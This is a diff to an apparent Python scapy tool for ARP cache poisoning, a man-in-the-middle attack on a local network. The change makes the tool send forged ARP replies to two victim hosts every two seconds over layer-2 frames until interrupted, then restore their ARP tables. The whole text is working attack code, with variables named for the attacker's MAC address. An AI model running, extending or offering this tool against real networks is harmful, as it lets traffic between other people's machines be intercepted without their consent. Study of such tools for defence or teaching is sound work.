@@ -1,9 +1,10 @@
 #!/usr/bin/env python3
 
-from scapy.all import conf, get_if_addr, get_if_hwaddr, sniff, ARP, send
+from scapy.all import conf, get_if_addr, get_if_hwaddr, sniff, ARP, Ether, sendp
 import argparse
 import ipaddress
 import re
+import time
 
 def parse_arguments():
     parser = argparse.ArgumentParser(
@@ -47,8 +48,19 @@ def build_arp_packet(claimed_ip, recipient_ip, recipient_mac, attacker_mac):
         pdst=recipient_ip
     )
 
-def poison_arp(packet):
-    send(packet, verbose=False)
+def send_arp_packet(packet, interface):
+    frame = Ether(dst=packet.hwdst) / packet
+    sendp(frame, iface=interface, verbose=False)
+
+def restore_arp(args, interface):
+    packet_to_src = build_arp_packet(
+        args.ip_target, args.ip_src, args.mac_src, args.mac_target
+    )
+    packet_to_target = build_arp_packet(
+        args.ip_src, args.ip_target, args.mac_target, args.mac_src
+    )
+    send_arp_packet(packet_to_src, interface)
+    send_arp_packet(packet_to_target, interface)
 
 def capture_packets(interface):
     print(f"Listening on {interface}...")
@@ -83,10 +95,17 @@ def main():
     packet_to_src.show()
     packet_to_target.show()
 
-    poison_arp(packet_to_src)
-    poison_arp(packet_to_target)
-
-    capture_packets(interface)
+    print("Sending ARP replies. Press Ctrl+C to restore the ARP tables.")
+    try:
+        while True:
+            send_arp_packet(packet_to_src, interface)
+            send_arp_packet(packet_to_target, interface)
+            time.sleep(2)
+    except KeyboardInterrupt:
+        print("\nStopping ARP poisoning.")
+    finally:
+        restore_arp(args, interface)
+        print("ARP restoration packets sent.")
 
 if __name__ == "__main__":
     main()
